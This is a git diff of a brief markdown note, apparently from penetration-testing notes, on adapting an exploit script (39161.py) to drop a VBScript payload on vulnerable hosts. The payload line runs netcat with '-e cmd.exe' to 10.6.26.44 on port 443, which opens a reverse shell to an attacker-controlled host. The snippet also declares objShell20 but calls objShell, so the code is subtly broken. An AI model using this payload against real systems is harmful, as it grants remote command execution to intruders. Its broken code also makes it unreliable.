@@ -1,9 +1,9 @@
-# # CanvasTools
-## # **39161.py**
+# CanvasTools
+## **39161.py**
 
 ### Updates to 39161.py to yield below script.vbs for execution on hosts vulnerable:
-### type script.vbs
+type script.vbs
 ----
-Set objShell20= CreateObject("WScript.Shell")
-objShell.Exec("C:\Users\Public\nc.exe -d 10.6.26.44 443 -e cmd.exe")
+`Set objShell20= CreateObject("WScript.Shell")`
+`objShell.Exec("C:\Users\Public\nc.exe -d 10.6.26.44 443 -e cmd.exe")`
 ----
